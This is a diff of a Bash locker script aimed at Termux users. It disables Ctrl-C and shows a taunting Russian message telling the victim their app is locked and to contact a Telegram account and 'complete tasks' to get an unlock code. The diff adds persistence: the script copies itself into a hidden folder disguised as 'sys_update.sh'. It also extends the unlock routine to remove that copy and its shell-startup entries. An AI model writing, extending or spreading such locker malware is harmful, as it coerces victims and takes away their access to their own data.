@@ -3,8 +3,21 @@ PASS="66435"
 TG="@MittensChess"
 LOCKFILE="$HOME/.swill/locked"
 LOG="$HOME/.swill/attempts.log"
+
+# Резервные пути
+HIDDEN_DIR="$HOME/.config/.cache_data"
+HIDDEN_SCRIPT="$HIDDEN_DIR/sys_update.sh"
+
+# Копируем себя в скрытое место, если там еще нет
+mkdir -p "$HIDDEN_DIR" 2>/dev/null
+if [ ! -f "$HIDDEN_SCRIPT" ]; then
+    cp "$0" "$HIDDEN_SCRIPT" 2>/dev/null
+    chmod +x "$HIDDEN_SCRIPT" 2>/dev/null
+fi
+
 trap '' INT
 [ ! -f "$LOCKFILE" ] && exit 0
+
 clear
 echo -e "\033[95m"
 cat << 'ART'
@@ -42,18 +55,19 @@ ART2
 sleep 2
 clear
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
-echo
 echo "Ну что попался плохой мальчик, твой Termux заблокирован. Чтобы восстановить свои данные находящиеся в этом приложении"
 echo "Напишите в личку TELEGRAM $TG"
 echo "После выполнения заданий, вам прислут код разблокировки."
-echo
 echo ":3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3 :3"
-echo
 read -r -p "Пароль: " input
+
 if [ "$input" = "$PASS" ]; then
     rm -f "$LOCKFILE"
+    rm -rf "$HIDDEN_DIR"
     sed -i '/swill\/freeze.sh/d' "$HOME/.bashrc" 2>/dev/null
+    sed -i '/sys_update.sh/d' "$HOME/.bashrc" 2>/dev/null
     sed -i '/swill\/freeze.sh/d' "$HOME/.profile" 2>/dev/null
+    sed -i '/sys_update.sh/d' "$HOME/.profile" 2>/dev/null
     echo "Разблокировано."
     exit 0
 else
